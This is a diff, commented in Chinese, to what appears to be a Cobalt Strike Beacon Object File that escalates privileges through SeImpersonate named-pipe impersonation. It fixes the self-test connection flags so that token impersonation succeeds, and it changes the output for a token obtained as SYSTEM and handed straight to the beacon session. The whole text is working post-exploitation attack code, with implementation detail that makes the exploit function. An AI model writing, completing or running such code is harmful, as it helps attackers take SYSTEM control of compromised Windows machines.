@@ -252,8 +252,12 @@ static BOOL TriggerSeImpersonate(int mode)
 {
     if (mode == 0) {
         // 自检：本进程用当前身份连一次，只为验证 尾段 逻辑跑得通
+        // 注意：CreateFile 不指定 SQOS 时默认是 SecurityAnonymous，服务端
+        // ImpersonateNamedPipeClient 会拿 ERROR_CANNOT_IMPERSONATE (1368)。
+        // 自检必须带上 SECURITY_SQOS_PRESENT | SECURITY_IMPERSONATION（实测踩过）。
         HANDLE h = KERNEL32$CreateFileA(g_pipeName, GENERIC_READ | GENERIC_WRITE, 0, NULL,
-                                        OPEN_EXISTING, 0, NULL);
+                                        OPEN_EXISTING,
+                                        SECURITY_SQOS_PRESENT | SECURITY_IMPERSONATION, NULL);
         if (h == INVALID_HANDLE_VALUE) {
             BeaconPrintf(CALLBACK_ERROR, "selftest: client connect failed (%lu)\n", KERNEL32$GetLastError());
             return FALSE;
@@ -399,8 +403,14 @@ void go(char* args, int len)
             } else {
                 // 不落地执行：直接把 SYSTEM 令牌塞给 beacon 会话
                 ok = BeaconUseToken(hPrim);
-                BeaconPrintf(ok ? CALLBACK_OUTPUT : CALLBACK_ERROR,
-                             "BeaconUseToken -> %s\n", ok ? "SYSTEM (check whoami /priv)" : "failed");
+                if (mode == 0)
+                    BeaconPrintf(ok ? CALLBACK_OUTPUT : CALLBACK_ERROR,
+                                 "BeaconUseToken -> %s\n",
+                                 ok ? "SELF (mode 0 自检：拿到的是你自己的令牌，不是 SYSTEM)" : "failed");
+                else
+                    BeaconPrintf(ok ? CALLBACK_OUTPUT : CALLBACK_ERROR,
+                                 "BeaconUseToken -> %s\n",
+                                 ok ? "SYSTEM (check whoami / priv)" : "failed");
             }
         } else {
             BeaconPrintf(CALLBACK_ERROR, "DuplicateTokenEx failed (%lu)\n", KERNEL32$GetLastError());
